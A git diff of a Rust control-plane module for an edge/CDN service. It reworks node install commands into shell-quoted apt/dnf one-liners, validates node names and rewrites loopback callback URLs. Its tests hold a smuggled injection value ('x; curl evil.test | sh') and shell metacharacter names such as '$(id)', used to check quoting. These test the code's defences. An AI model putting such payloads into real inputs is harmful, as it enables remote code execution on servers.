@@ -7,9 +7,8 @@ use crate::repository;
 use crate::service::agent_http;
 use crate::state::AppState;
 use axum::{
-    extract::{Path, Query, State},
-    http::{header, HeaderMap, HeaderValue, StatusCode},
-    response::{IntoResponse, Response},
+    extract::{ConnectInfo, Path, Query, State},
+    http::{HeaderMap, StatusCode},
     Json,
 };
 use serde::{Deserialize, Serialize};
@@ -37,9 +36,6 @@ pub struct NodeDto {
     pub city: String,
     pub weight: i32,
     pub max_bandwidth_mbps: i32,
-    /// Opaque JSON text produced by the console's "add edge" wizard. Empty when
-    /// the node was registered without one.
-    pub edge_profile: String,
 }
 
 fn to_dto(r: repository::NodeRow) -> NodeDto {
@@ -68,31 +64,15 @@ fn to_dto(r: repository::NodeRow) -> NodeDto {
         city: r.city,
         weight: r.weight,
         max_bandwidth_mbps: r.max_bandwidth_mbps,
-        // The profile carries the rendered edge.env (node token + shared
-        // secrets). General list/detail responses must not expose it; the
-        // node fetches it through the token-authenticated /edge/config route.
-        edge_profile: profile_without_env(&r.edge_profile),
     }
-}
-
-/// Strip the rendered `edge.env` from a profile before it enters an API DTO.
-///
-/// Fail closed (`{}`) on malformed JSON rather than returning a blob that might
-/// still contain the secret-bearing `env` field.
-fn profile_without_env(raw: &str) -> String {
-    let Ok(mut value) = serde_json::from_str::<serde_json::Value>(raw) else {
-        return "{}".to_string();
-    };
-    if let Some(object) = value.as_object_mut() {
-        object.remove("env");
-    }
-    value.to_string()
 }
 
 #[derive(Serialize)]
 pub struct InstallCommands {
-    pub binary: String,
-    pub docker: String,
+    /// `curl` + `apt install` one-liner (Debian/Ubuntu).
+    pub apt: String,
+    /// `curl` + `dnf install` one-liner (RHEL/Fedora/openSUSE; zypper reads the same .rpm).
+    pub dnf: String,
 }
 
 #[derive(Serialize)]
@@ -137,8 +117,6 @@ pub struct CreateNodeRequest {
     pub city: Option<String>,
     pub weight: Option<i32>,
     pub max_bandwidth_mbps: Option<i32>,
-    /// Hardware profile from the console wizard (JSON object, opaque here).
-    pub edge_profile: Option<String>,
 }
 
 #[derive(Deserialize)]
@@ -247,8 +225,6 @@ pub struct UpdateNodeRequest {
     pub city: Option<String>,
     pub weight: Option<i32>,
     pub max_bandwidth_mbps: Option<i32>,
-    /// Hardware profile from the console wizard (JSON object, opaque here).
-    pub edge_profile: Option<String>,
 }
 
 #[derive(Deserialize)]
@@ -430,41 +406,21 @@ fn shell_quote(value: &str) -> String {
     out
 }
 
-/// The profile also carries the rendered `edge.env` so a node token can fetch
-/// its configuration; the old 8 KiB bound is too small for that file.
-const MAX_EDGE_PROFILE_BYTES: usize = 128 * 1024;
-
-/// Extract the rendered `edge.env` from the opaque profile JSON.
-fn edge_env_from_profile(raw: &str) -> Option<String> {
-    let value: serde_json::Value = serde_json::from_str(raw).ok()?;
-    value
-        .get("env")
-        .and_then(|env| env.as_str())
-        .filter(|env| !env.trim().is_empty())
-        .map(ToOwned::to_owned)
-}
-
-/// Values pasted verbatim into `export X=...` or `docker run -e X=...`.
-///
-/// Region names are operator labels; anything outside this set is almost
-/// certainly a mistake or an injection attempt and is rejected up front instead
-/// of being quoted and stored.
-/// The console owns the profile shape; the control plane only enforces that it
-/// is a bounded JSON object, so a malformed blob cannot break the drawer.
-fn validate_edge_profile(raw: &str) -> Result<String, String> {
-    let trimmed = raw.trim();
-    if trimmed.is_empty() {
-        return Ok(String::new());
+/// Node names double as the edge's `NODE_ID`; keep them inside the charset the
+/// package's configure script accepts, so a node cannot be created that the
+/// installer would then refuse.
+fn validate_name(raw: &str) -> Result<String, String> {
+    let name = raw.trim();
+    if name.is_empty() || name.len() > 64 {
+        return Err("name must be 1-64 characters".into());
     }
-    if trimmed.len() > MAX_EDGE_PROFILE_BYTES {
-        return Err("edge_profile is too large".into());
+    if !name
+        .chars()
+        .all(|c| c.is_ascii_alphanumeric() || matches!(c, '-' | '_' | '.' | ':'))
+    {
+        return Err("name may only contain letters, digits, '-', '_', '.' and ':'".into());
     }
-    let value: serde_json::Value =
-        serde_json::from_str(trimmed).map_err(|_| "edge_profile must be valid JSON".to_string())?;
-    if !value.is_object() {
-        return Err("edge_profile must be a JSON object".into());
-    }
-    Ok(value.to_string())
+    Ok(name.to_string())
 }
 
 fn validate_region(region: &str) -> Result<String, String> {
@@ -513,16 +469,6 @@ fn validate_agent_url(agent_url: &str) -> Result<String, String> {
     Ok(trimmed.trim_end_matches('/').to_string())
 }
 
-/// Pick a management bind address that the control plane can actually reach.
-///
-/// `AGENT_URL` is what the control plane calls; `EDGE_ADMIN_LISTEN` is what the
-/// edge binds. They used to be hardcoded independently (public callback URL,
-/// loopback listener), so purge/cert/ACME failed while heartbeats still looked
-/// healthy.
-///
-/// The edge parses the listener as a `SocketAddr`, so an `AGENT_URL` hostname
-/// cannot be bound directly. In that case keep the safe loopback default and
-/// let the operator override it; an IP literal is bound exactly.
 /// Warn when the control plane will call an edge over plaintext HTTP.
 ///
 /// Agent callbacks carry the node token, and certificate pushes carry private
@@ -548,102 +494,68 @@ fn warn_if_plaintext_agent_url(name: &str, agent_url: &str) {
     }
 }
 
-fn admin_listen_for(agent_url: &str) -> String {
-    let trimmed = agent_url.trim();
-    let rest = trimmed
-        .strip_prefix("https://")
-        .or_else(|| trimmed.strip_prefix("http://"));
-    let Some(rest) = rest else {
-        return "127.0.0.1:8081".into();
-    };
-    let authority = rest.split('/').next().unwrap_or("");
-    let (host, port) = if let Some(after_bracket) = authority.strip_prefix('[') {
-        match after_bracket.split_once(']') {
-            Some((host, rest)) => (host, rest.strip_prefix(':').unwrap_or("8081")),
-            None => return "127.0.0.1:8081".into(),
-        }
-    } else if let Some((host, port)) = authority.rsplit_once(':') {
-        (host, port)
+/// Release tag this control plane was built from.
+///
+/// `build.rs` stamps `<version>+<git hash>`; the release tag is the version
+/// without that suffix and always v-prefixed.
+fn release_tag() -> String {
+    let raw = crate::version::VERSION.split('+').next().unwrap_or("").trim();
+    let raw = raw.trim_start_matches('v');
+    if raw.is_empty() {
+        "v0.0.0".to_string()
     } else {
-        (authority, "8081")
-    };
-    let port: u16 = port.parse().unwrap_or(8081);
-    match host.parse::<std::net::IpAddr>() {
-        Ok(ip) => std::net::SocketAddr::new(ip, port).to_string(),
-        // Hostnames are legal in AGENT_URL but not in EDGE_ADMIN_LISTEN, which
-        // the edge parses as a SocketAddr. Loopback is the safe fallback.
-        Err(_) => format!("127.0.0.1:{port}"),
+        format!("v{raw}")
     }
 }
 
-fn install_commands(
-    base: &str,
-    name: &str,
-    region: &str,
-    public_ip: &str,
-    agent_url: &str,
-    token: &str,
-) -> InstallCommands {
-    let agent_url = if agent_url.trim().is_empty() {
-        "http://<节点公网IP>:8081".to_string()
+/// Package file names produced by `packaging/build-packages.sh`.
+///
+/// The RPM release is `1` for a plain version and `0.<suffix>` for pre-releases,
+/// mirroring the packager's `sed 's/[^A-Za-z0-9.]/./g'`.
+fn package_names(version: &str) -> (String, String) {
+    let v = version.trim_start_matches('v');
+    let deb = format!("lagran-edge_{v}_amd64.deb");
+    let cut = v.find(['-', '+']).unwrap_or(v.len());
+    let (core, suffix) = v.split_at(cut);
+    let release = if suffix.is_empty() {
+        "1".to_string()
     } else {
-        agent_url.trim_end_matches('/').to_string()
+        let cleaned: String = suffix[1..]
+            .chars()
+            .map(|c| if c.is_ascii_alphanumeric() || c == '.' { c } else { '.' })
+            .collect();
+        format!("0.{cleaned}")
     };
-    let region = if region.is_empty() { "default" } else { region };
-    // Substituting the placeholder first means the public IP also drives the
-    // management bind for callers that did not pass an agent URL.
-    let effective_agent_url = agent_url.replace("<节点公网IP>", public_ip);
-    let admin_listen = admin_listen_for(&effective_agent_url);
+    let rpm = format!("lagran-edge-{core}-{release}.x86_64.rpm");
+    (deb, rpm)
+}
 
-    // Every value interpolated below comes from an API request and the output is
-    // a script an operator pastes into a root shell on the edge host, so each one
-    // is single-quoted. The previous code interpolated raw values with `format!`,
-    // which turned a crafted `region` into arbitrary root command execution.
+/// One-line install commands for a new edge node.
+///
+/// The operator supplies NODE_ID and NODE_REGION; CONTROL_URL and AGENT_TOKEN
+/// are generated by the control plane. Every value is shell-quoted because the
+/// result is pasted into a root shell on the edge host.
+fn install_commands(base: &str, name: &str, region: &str, token: &str) -> InstallCommands {
+    let tag = release_tag();
+    let (deb, rpm) = package_names(&tag);
+    let repo = crate::api::system::update_repo();
     let base_q = shell_quote(base);
     let name_q = shell_quote(name);
-    let region_q = shell_quote(region);
-    let ip_q = shell_quote(public_ip);
-    let agent_q = shell_quote(&agent_url);
-    let admin_q = shell_quote(&admin_listen);
+    let region_q = shell_quote(if region.is_empty() { "default" } else { region });
     let token_q = shell_quote(token);
-    // The default `<节点公网IP>` placeholder is not a shell value; substitute
-    // the real public IP when the caller did not supply an agent URL.
-    let agent_q = agent_q.replace("<节点公网IP>", &public_ip.replace('\'', ""));
-
-    let binary = format!(
-        r#"# 在边缘服务器上执行（当前目录包含 lagran-edge 二进制）
-export CONTROL_URL={base_q}
-export NODE_ID={name_q}
-export NODE_REGION={region_q}
-export PUBLIC_IP={ip_q}
-export AGENT_URL={agent_q}
-export AGENT_TOKEN={token_q}
-export EDGE_LISTEN=0.0.0.0:80
-# 管理面跟随 AGENT_URL 绑定：purge / certs / update 等接口只允许控制面来源访问。
-export EDGE_ADMIN_LISTEN={admin_q}
-export CACHE_BACKEND=memory
-
-./lagran-edge"#
+    let deb_url = shell_quote(&format!(
+        "https://github.com/{repo}/releases/download/{tag}/{deb}"
+    ));
+    let rpm_url = shell_quote(&format!(
+        "https://github.com/{repo}/releases/download/{tag}/{rpm}"
+    ));
+    let env = format!(
+        "sudo env NODE_ID={name_q} NODE_REGION={region_q} CONTROL_URL={base_q} AGENT_TOKEN={token_q}"
     );
-
-    let docker = format!(
-        r#"docker run -d --name lagran-edge-{name_q} --restart=always \
-  -p 80:80 \
-  -e CONTROL_URL={base_q} \
-  -e NODE_ID={name_q} \
-  -e NODE_REGION={region_q} \
-  -e PUBLIC_IP={ip_q} \
-  -e AGENT_URL={agent_q} \
-  -e AGENT_TOKEN={token_q} \
-  -e EDGE_LISTEN=0.0.0.0:80 \
-  -e EDGE_ADMIN_LISTEN=127.0.0.1:8081 \
-  -e CACHE_BACKEND=memory \
-  -v /var/lib/lagran/cache:/data/cache \
-  -e DISK_CACHE_DIR=/data/cache \
-  lagran-edge:latest"#
-    );
-
-    InstallCommands { binary, docker }
+    InstallCommands {
+        apt: format!("curl -fsSL -o /tmp/{deb} {deb_url} \\\n  && {env} apt install -y /tmp/{deb}"),
+        dnf: format!("curl -fsSL -o /tmp/{rpm} {rpm_url} \\\n  && {env} dnf install -y /tmp/{rpm}"),
+    }
 }
 
 /// Node inventory (including agent URLs) is infrastructure data: admin only.
@@ -731,16 +643,9 @@ pub async fn create(
     Json(req): Json<CreateNodeRequest>,
 ) -> Result<(StatusCode, Json<CreateNodeResponse>), (StatusCode, Json<ErrorBody>)> {
     admin(&actor)?;
-    let name = req.name.trim();
-    if name.is_empty() || name.len() > 64 {
-        return Err((
-            StatusCode::BAD_REQUEST,
-            Json(ErrorBody {
-                error: "name must be 1-64 characters".into(),
-            }),
-        ));
-    }
-    if repository::get_node_by_name(&state.pool, name)
+    let name = validate_name(&req.name)
+        .map_err(|e| (StatusCode::BAD_REQUEST, Json(ErrorBody { error: e })))?;
+    if repository::get_node_by_name(&state.pool, &name)
         .await
         .map_err(|_| db_error())?
         .is_some()
@@ -760,18 +665,11 @@ pub async fn create(
         .map_err(|e| (StatusCode::BAD_REQUEST, Json(ErrorBody { error: e })))?;
     let agent_url = validate_agent_url(req.agent_url.as_deref().unwrap_or(""))
         .map_err(|e| (StatusCode::BAD_REQUEST, Json(ErrorBody { error: e })))?;
-    // Validated before the row is created: a malformed profile must not leave a
-    // half-configured node behind.
-    let edge_profile = match req.edge_profile.as_deref() {
-        Some(raw) => validate_edge_profile(raw)
-            .map_err(|e| (StatusCode::BAD_REQUEST, Json(ErrorBody { error: e })))?,
-        None => String::new(),
-    };
     let base = public_base(&state, &headers);
 
     let row = repository::create_node(
         &state.pool,
-        name,
+        &name,
         &region,
         req.ip.as_deref().unwrap_or(""),
         &agent_url,
@@ -796,7 +694,7 @@ pub async fn create(
     })?;
 
     let country = normalize_country(req.country.as_deref().unwrap_or("CN"));
-    let mut row = repository::update_node_meta(
+    let row = repository::update_node_meta(
         &state.pool,
         row.id,
         req.public_ip.as_deref().unwrap_or(""),
@@ -811,19 +709,11 @@ pub async fn create(
     .map_err(|_| db_error())?
     .unwrap_or(row);
 
-    if !edge_profile.is_empty() {
-        repository::update_node_edge_profile(&state.pool, row.id, &edge_profile)
-            .await
-            .map_err(|_| db_error())?;
-        // Keep the response consistent with what was stored, without a re-read.
-        row.edge_profile = edge_profile;
-    }
-
     let _ = repository::insert_audit(
         &state.pool,
         &actor.email,
         "node.create",
-        name,
+        &name,
         &format!("region={region} agent_url={agent_url}"),
     )
     .await;
@@ -836,7 +726,7 @@ pub async fn create(
     state.agent_tokens.forget_miss(&token);
 
     warn_if_plaintext_agent_url(&row.name, &row.agent_url);
-    let commands = install_commands(&base, name, &region, &row.public_ip, &agent_url, &token);
+    let commands = install_commands(&base, &name, &region, &token);
     Ok((
         StatusCode::CREATED,
         Json(CreateNodeResponse {
@@ -847,66 +737,6 @@ pub async fn create(
             waf_rulepack_configured: !state.config.waf_rulepack_secret.trim().is_empty(),
         }),
     ))
-}
-
-#[derive(Deserialize)]
-pub struct EdgeConfigQuery {
-    /// `NODE_ID`; optional because the agent token already identifies the node.
-    pub edge: Option<String>,
-}
-
-/// `GET /api/v1/edge/config?edge=<NODE_ID>` — the node's rendered `edge.env`.
-///
-/// The caller must present the node's own `X-Lagran-Agent-Token`. The token is
-/// bound to a node name, so one edge cannot fetch another node's file. The
-/// response contains the node token and shared WAF/challenge secrets, so it is
-/// marked `no-store` and should only travel over the control plane channel.
-pub async fn edge_config(
-    State(state): State<AppState>,
-    agent: AgentAuth,
-    Query(query): Query<EdgeConfigQuery>,
-) -> Result<Response, (StatusCode, Json<ErrorBody>)> {
-    let requested = query.edge.as_deref().unwrap_or("").trim();
-    if !requested.is_empty() && requested != agent.node_name {
-        return Err((
-            StatusCode::FORBIDDEN,
-            Json(ErrorBody {
-                error: "edge does not match the agent token".into(),
-            }),
-        ));
-    }
-
-    let row = repository::get_node_by_name(&state.pool, &agent.node_name)
-        .await
-        .map_err(|_| db_error())?
-        .ok_or_else(|| {
-            (
-                StatusCode::NOT_FOUND,
-                Json(ErrorBody {
-                    error: "node not found".into(),
-                }),
-            )
-        })?;
-
-    let Some(env) = edge_env_from_profile(&row.edge_profile) else {
-        return Err((
-            StatusCode::CONFLICT,
-            Json(ErrorBody {
-                error: "no generated edge.env for this node; save it again from the console wizard"
-                    .into(),
-            }),
-        ));
-    };
-
-    let mut response = env.into_response();
-    response.headers_mut().insert(
-        header::CONTENT_TYPE,
-        HeaderValue::from_static("text/plain; charset=utf-8"),
-    );
-    response
-        .headers_mut()
-        .insert(header::CACHE_CONTROL, HeaderValue::from_static("no-store"));
-    Ok(response)
 }
 
 pub async fn detail(
@@ -929,14 +759,7 @@ pub async fn detail(
             )
         })?;
     let base = public_base(&state, &headers);
-    let commands = install_commands(
-        &base,
-        &row.name,
-        &row.region,
-        &row.public_ip,
-        &row.agent_url,
-        &row.auth_token,
-    );
+    let commands = install_commands(&base, &row.name, &row.region, &row.auth_token);
     Ok(Json(NodeDetailResponse {
         token: row.auth_token.clone(),
         commands,
@@ -966,20 +789,8 @@ pub async fn update(
             )
         })?;
 
-    let name = req
-        .name
-        .as_deref()
-        .unwrap_or(&current.name)
-        .trim()
-        .to_string();
-    if name.is_empty() || name.len() > 64 {
-        return Err((
-            StatusCode::BAD_REQUEST,
-            Json(ErrorBody {
-                error: "name must be 1-64 characters".into(),
-            }),
-        ));
-    }
+    let name = validate_name(req.name.as_deref().unwrap_or(&current.name))
+        .map_err(|e| (StatusCode::BAD_REQUEST, Json(ErrorBody { error: e })))?;
     if name != current.name {
         if let Some(other) = repository::get_node_by_name(&state.pool, &name)
             .await
@@ -1002,13 +813,6 @@ pub async fn update(
         .map_err(|e| (StatusCode::BAD_REQUEST, Json(ErrorBody { error: e })))?;
     let agent_url = validate_agent_url(req.agent_url.as_deref().unwrap_or(&current.agent_url))
         .map_err(|e| (StatusCode::BAD_REQUEST, Json(ErrorBody { error: e })))?;
-    // Reject a malformed profile before touching any column.
-    let edge_profile = match req.edge_profile.as_deref() {
-        Some(raw) => validate_edge_profile(raw)
-            .map_err(|e| (StatusCode::BAD_REQUEST, Json(ErrorBody { error: e })))?,
-        None => String::new(),
-    };
-
     let row = repository::update_node(&state.pool, node_id, &name, &region, &agent_url)
         .await
         .map_err(|e| {
@@ -1039,10 +843,6 @@ pub async fn update(
             .max(0),
     )
     .await;
-    if !edge_profile.is_empty() {
-        // The re-read below refreshes `row`, so the response carries the profile.
-        let _ = repository::update_node_edge_profile(&state.pool, node_id, &edge_profile).await;
-    }
     let row = repository::get_node(&state.pool, node_id)
         .await
         .ok()
@@ -1148,6 +948,7 @@ pub async fn delete(
 pub async fn heartbeat(
     State(state): State<AppState>,
     agent: AgentAuth,
+    ConnectInfo(peer): ConnectInfo<std::net::SocketAddr>,
     Json(req): Json<HeartbeatRequest>,
 ) -> Result<Json<HeartbeatResponse>, (StatusCode, Json<serde_json::Value>)> {
     let node_id = req
@@ -1158,19 +959,20 @@ pub async fn heartbeat(
     if node_id != agent.node_name {
         return Err(node_mismatch());
     }
-    apply_heartbeat(&state, &node_id, &req).await
+    apply_heartbeat(&state, &node_id, &req, peer.ip()).await
 }
 
 pub async fn heartbeat_by_path(
     State(state): State<AppState>,
     agent: AgentAuth,
     Path(id): Path<String>,
+    ConnectInfo(peer): ConnectInfo<std::net::SocketAddr>,
     Json(req): Json<HeartbeatRequest>,
 ) -> Result<Json<HeartbeatResponse>, (StatusCode, Json<serde_json::Value>)> {
     if id != agent.node_name {
         return Err(node_mismatch());
     }
-    apply_heartbeat(&state, &id, &req).await
+    apply_heartbeat(&state, &id, &req, peer.ip()).await
 }
 
 fn node_mismatch() -> (StatusCode, Json<serde_json::Value>) {
@@ -1180,6 +982,39 @@ fn node_mismatch() -> (StatusCode, Json<serde_json::Value>) {
             "error": "node_id does not match the agent token"
         })),
     )
+}
+
+/// Replace a loopback callback host with the address the heartbeat came from.
+///
+/// The edge package defaults `AGENT_URL` to `http://127.0.0.1:<admin port>`; the
+/// control plane cannot call that from another host, which would silently break
+/// purge / certificate push / upgrades. The heartbeat itself tells us where the
+/// edge really is, so keep its port and swap in the observed peer address.
+fn reachable_agent_url(reported: &str, peer: std::net::IpAddr) -> String {
+    let reported = reported.trim();
+    if reported.is_empty() {
+        return String::new();
+    }
+    let Ok(mut url) = reqwest::Url::parse(reported) else {
+        return reported.to_string();
+    };
+    let loopback_host = url
+        .host_str()
+        .map(|host| {
+            host == "localhost"
+                || host
+                    .parse::<std::net::IpAddr>()
+                    .map(|ip| ip.is_loopback())
+                    .unwrap_or(false)
+        })
+        .unwrap_or(false);
+    if !loopback_host || peer.is_loopback() {
+        return reported.to_string();
+    }
+    if url.set_host(Some(&peer.to_string())).is_err() {
+        return reported.to_string();
+    }
+    url.to_string()
 }
 
 /// Validate the identity fields a heartbeat writes into the node table.
@@ -1238,6 +1073,7 @@ async fn apply_heartbeat(
     state: &AppState,
     node_id: &str,
     req: &HeartbeatRequest,
+    peer: std::net::IpAddr,
 ) -> Result<Json<HeartbeatResponse>, (StatusCode, Json<serde_json::Value>)> {
     if let Err(error) = validate_heartbeat(req) {
         tracing::warn!(node = %node_id, %error, "rejected heartbeat with invalid identity fields");
@@ -1248,7 +1084,7 @@ async fn apply_heartbeat(
     }
     let region = req.region.clone().unwrap_or_default();
     let ip = req.ip.as_deref().unwrap_or("").trim().to_string();
-    let agent_url = req.agent_url.as_deref().unwrap_or("").trim().to_string();
+    let agent_url = reachable_agent_url(req.agent_url.as_deref().unwrap_or(""), peer);
     let version = req.version.clone().unwrap_or_default();
     let active = req.active_connections.map(|v| v as i64);
 
@@ -1322,27 +1158,18 @@ mod tests {
     }
 
     #[test]
-    fn install_commands_never_contain_raw_injection() {
-        let cmds = install_commands(
-            "https://cp.example.test",
-            "edge-1",
-            "cn-north",
-            "203.0.113.7",
-            "http://203.0.113.7:8081",
-            "tok",
-        );
-        assert!(cmds.binary.contains("export NODE_REGION='cn-north'"));
-        assert!(cmds.binary.contains("export AGENT_TOKEN='tok'"));
-        // The binary command binds the callback address, so the control
-        // plane can actually reach purge/cert/ACME.
-        assert!(cmds.binary.contains("EDGE_ADMIN_LISTEN='203.0.113.7:8081'"));
-        // A host IP does not exist inside a bridge container; Docker keeps the
-        // loopback default (use host networking for cross-host callbacks).
-        assert!(cmds.docker.contains("EDGE_ADMIN_LISTEN=127.0.0.1:8081"));
-        assert!(!cmds.binary.contains("0.0.0.0:8081"));
-        assert!(!cmds.docker.contains("0.0.0.0:8081"));
-        // The admin port must not be published by docker either.
-        assert!(!cmds.docker.contains("-p 8081:8081"));
+    fn install_commands_use_the_four_identity_parameters() {
+        let cmds = install_commands("https://cp.example.test", "edge-1", "cn-north", "tok");
+        for cmd in [&cmds.apt, &cmds.dnf] {
+            assert!(cmd.contains("NODE_ID='edge-1'"), "{cmd}");
+            assert!(cmd.contains("NODE_REGION='cn-north'"), "{cmd}");
+            assert!(cmd.contains("CONTROL_URL='https://cp.example.test'"), "{cmd}");
+            assert!(cmd.contains("AGENT_TOKEN='tok'"), "{cmd}");
+        }
+        assert!(cmds.apt.contains("apt install -y"));
+        assert!(cmds.apt.contains("lagran-edge_"));
+        assert!(cmds.dnf.contains("dnf install -y"));
+        assert!(cmds.dnf.contains(".x86_64.rpm"));
     }
 
     #[test]
@@ -1351,17 +1178,55 @@ mod tests {
             "https://cp.example.test",
             "edge)",
             "x; curl evil.test | sh",
-            "203.0.113.7",
-            "http://a.test",
-            "tok",
+            "to'ken",
         );
         // The payload appears only inside single quotes.
-        assert!(cmds.binary.contains("'x; curl evil.test | sh'"));
-        assert!(!cmds.binary.contains("NODE_REGION=x;"));
-        assert!(cmds.docker.contains("'x; curl evil.test | sh'"));
+        assert!(cmds.apt.contains("'x; curl evil.test | sh'"));
+        assert!(!cmds.apt.contains("NODE_REGION=x;"));
+        assert!(cmds.apt.contains(r#"AGENT_TOKEN='to'\''ken'"#));
+        assert!(cmds.dnf.contains("'x; curl evil.test | sh'"));
+    }
+
+    #[test]
+    fn package_names_match_the_release_assets() {
+        assert_eq!(
+            package_names("v0.1.13"),
+            (
+                "lagran-edge_0.1.13_amd64.deb".to_string(),
+                "lagran-edge-0.1.13-1.x86_64.rpm".to_string()
+            )
+        );
+        assert_eq!(
+            package_names("v0.1.13-rc"),
+            (
+                "lagran-edge_0.1.13-rc_amd64.deb".to_string(),
+                "lagran-edge-0.1.13-0.rc.x86_64.rpm".to_string()
+            )
+        );
     }
 
     /// Heartbeats must not inject arbitrary strings into `edge_nodes`.
+    #[test]
+    fn loopback_callback_is_rewritten_to_the_observed_peer() {
+        let peer: std::net::IpAddr = "203.0.113.9".parse().unwrap();
+        assert_eq!(
+            reachable_agent_url("http://127.0.0.1:8081", peer),
+            "http://203.0.113.9:8081/"
+        );
+        // A routable callback is kept exactly as reported.
+        assert_eq!(
+            reachable_agent_url("http://10.0.0.2:8081", peer),
+            "http://10.0.0.2:8081"
+        );
+        // Same-host deployments keep loopback.
+        let local: std::net::IpAddr = "127.0.0.1".parse().unwrap();
+        assert_eq!(
+            reachable_agent_url("http://127.0.0.1:8081", local),
+            "http://127.0.0.1:8081"
+        );
+        assert_eq!(reachable_agent_url("", peer), "");
+    }
+
     #[test]
     fn heartbeat_identity_is_validated() {
         let valid = HeartbeatRequest {
@@ -1427,44 +1292,6 @@ mod tests {
     }
 
     #[test]
-    fn general_dtos_do_not_expose_the_rendered_env() {
-        let raw = serde_json::json!({
-            "hardware": { "cpuCores": 4 },
-            "infra": { "adminListen": "0.0.0.0:8081" },
-            "env": "AGENT_TOKEN=secret\n"
-        })
-        .to_string();
-        let stripped = profile_without_env(&raw);
-        let parsed: serde_json::Value = serde_json::from_str(&stripped).unwrap();
-        assert!(parsed.get("env").is_none());
-        assert!(parsed.get("hardware").is_some());
-        assert_eq!(profile_without_env("not json"), "{}");
-    }
-
-    #[test]
-    fn edge_env_is_extracted_from_the_profile() {
-        let raw = serde_json::json!({ "env": "CONTROL_URL=https://cp.example\n" }).to_string();
-        assert_eq!(
-            edge_env_from_profile(&raw).as_deref(),
-            Some("CONTROL_URL=https://cp.example\n")
-        );
-        assert!(edge_env_from_profile("{}").is_none());
-        assert!(edge_env_from_profile(r#"{"env":"   "}"#).is_none());
-        assert!(edge_env_from_profile("not json").is_none());
-    }
-
-    #[test]
-    fn profile_size_allows_the_rendered_env() {
-        let env = "A=1\n".repeat(20_000);
-        let raw = serde_json::json!({ "env": env }).to_string();
-        assert!(validate_edge_profile(&raw).is_ok());
-
-        let huge = "A=1\n".repeat(100_000);
-        let raw = serde_json::json!({ "env": huge }).to_string();
-        assert!(validate_edge_profile(&raw).is_err());
-    }
-
-    #[test]
     fn public_summary_omits_agent_credentials_and_addresses() {
         let row = repository::NodeRow {
             id: uuid::Uuid::nil(),
@@ -1487,44 +1314,25 @@ mod tests {
             city: "Beijing".into(),
             weight: 1,
             max_bandwidth_mbps: 1000,
-            edge_profile: r#"{"env":"SECRET=1"}"#.into(),
         };
         let json = serde_json::to_value(to_summary_dto(row)).unwrap();
         assert_eq!(json["name"], "edge-1");
         assert_eq!(json["city"], "Beijing");
         assert_eq!(json["country"], "CN");
         assert_eq!(json["cpu_usage"], 12.5);
-        for secret in [
-            "agent_url",
-            "auth_token",
-            "edge_profile",
-            "ip",
-            "public_ip",
-            "isp",
-        ] {
+        for secret in ["agent_url", "auth_token", "ip", "public_ip", "isp"] {
             assert!(json.get(secret).is_none(), "{secret} leaked in summary");
         }
     }
 
     #[test]
-    fn admin_listen_matches_the_callback_url() {
-        // No callback configured: keep the loopback default.
-        assert_eq!(admin_listen_for(""), "127.0.0.1:8081");
-        // An IP literal is bound exactly, so purge/cert reach the edge.
-        assert_eq!(
-            admin_listen_for("http://203.0.113.7:8081"),
-            "203.0.113.7:8081"
-        );
-        assert_eq!(
-            admin_listen_for("https://[2001:db8::1]:9443/"),
-            "[2001:db8::1]:9443"
-        );
-        // A hostname cannot be parsed as a SocketAddr by the edge; fall back.
-        assert_eq!(
-            admin_listen_for("http://edge-1.internal:8081"),
-            "127.0.0.1:8081"
-        );
-        assert_eq!(admin_listen_for("not a url"), "127.0.0.1:8081");
+    fn node_name_validation_matches_the_package() {
+        assert_eq!(validate_name(" edge-1 ").unwrap(), "edge-1");
+        assert_eq!(validate_name("edge:1").unwrap(), "edge:1");
+        for bad in ["", "a b", "a;b", "a/b", "$(id)", "a'b"] {
+            assert!(validate_name(bad).is_err(), "{bad:?} must be rejected");
+        }
+        assert!(validate_name(&"a".repeat(65)).is_err());
     }
 
     #[test]
